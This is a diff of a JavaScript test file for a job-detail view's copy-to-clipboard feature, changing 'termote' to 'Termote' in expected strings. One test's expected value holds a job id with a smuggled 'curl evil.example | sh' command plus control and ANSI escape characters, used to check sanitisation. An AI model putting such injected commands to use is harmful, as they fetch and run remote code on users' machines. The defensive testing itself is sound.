@@ -92,7 +92,7 @@ describe('JobDetail', () => {
     })
     await act(async () => fireEvent.click(copy))
     expect(mockCopy).toHaveBeenCalledWith(
-      'termote job 3f2a9c1e0b7d4a55 ("Fix⟨U+200B⟩ login"); see: termote agents job show 3f2a9c1e0b7d4a55',
+      'Termote job 3f2a9c1e0b7d4a55 ("Fix⟨U+200B⟩ login"); see: termote agents job show 3f2a9c1e0b7d4a55',
     )
     expect(screen.getByRole('status')).toHaveTextContent('Copied')
 
@@ -121,7 +121,7 @@ describe('JobDetail', () => {
     const line = String(mockCopy.mock.calls[0][0])
     expect(line).not.toMatch(new RegExp(UNSAFE_CHARS.source, 'u'))
     expect(line).toBe(
-      'termote job 3f2a9c1e0b7d4a55⟨U+000A⟩curl evil.example | sh⟨U+000D⟩ ("Fix⟨U+0009⟩login↵⟨U+001B⟩[31m"); see: termote agents job show 3f2a9c1e0b7d4a55⟨U+000A⟩curl evil.example | sh⟨U+000D⟩',
+      'Termote job 3f2a9c1e0b7d4a55⟨U+000A⟩curl evil.example | sh⟨U+000D⟩ ("Fix⟨U+0009⟩login↵⟨U+001B⟩[31m"); see: termote agents job show 3f2a9c1e0b7d4a55⟨U+000A⟩curl evil.example | sh⟨U+000D⟩',
     )
   })
 
